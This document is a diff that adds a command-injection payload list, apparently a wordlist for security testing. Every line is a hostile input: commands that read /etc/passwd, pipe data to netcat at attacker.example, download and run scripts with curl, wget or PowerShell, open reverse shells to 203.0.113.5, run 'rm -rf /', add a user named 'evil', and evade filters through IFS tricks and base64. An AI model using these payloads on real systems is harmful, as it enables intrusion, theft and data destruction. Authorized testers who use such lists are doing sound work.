@@ -1,0 +1,41 @@
+# OS command injection. One payload per line; lines starting with "# " are
+# comments.
+; id
+;id
+| id
+|| id
+& whoami
+&& whoami
+; cat /etc/passwd
+| cat /etc/passwd
+`id`
+$(id)
+$(cat /etc/passwd)
+127.0.0.1; ls -la
+127.0.0.1 && cat /etc/passwd
+127.0.0.1 | nc attacker.example 4444
+example.com;wget http://attacker.example/x.sh -O /tmp/x.sh
+example.com;curl http://attacker.example/x.sh|sh
+; curl -s http://attacker.example/x | bash
+; bash -i >& /dev/tcp/203.0.113.5/4444 0>&1
+; nc -e /bin/sh 203.0.113.5 4444
+; rm -rf /
+; sleep 10
+| sleep 10
+; ping -c 10 127.0.0.1
+%0aid
+%0a cat /etc/passwd
+;${IFS}cat${IFS}/etc/passwd
+;cat$IFS/etc/passwd
+;c'a't /etc/passwd
+;/bin/c?t /etc/pass??
+;{cat,/etc/passwd}
+| powershell -nop -c "iex(New-Object Net.WebClient).DownloadString('http://attacker.example/x')"
+& cmd /c dir
+| cmd.exe /c type C:\windows\win.ini
+& net user evil P@ssw0rd /add
+; python -c 'import os;os.system("id")'
+; perl -e 'exec "/bin/sh"'
+$(echo aWQ= | base64 -d)
+; echo cHduZWQ= | base64 -d | sh
+& ping -n 10 127.0.0.1 &
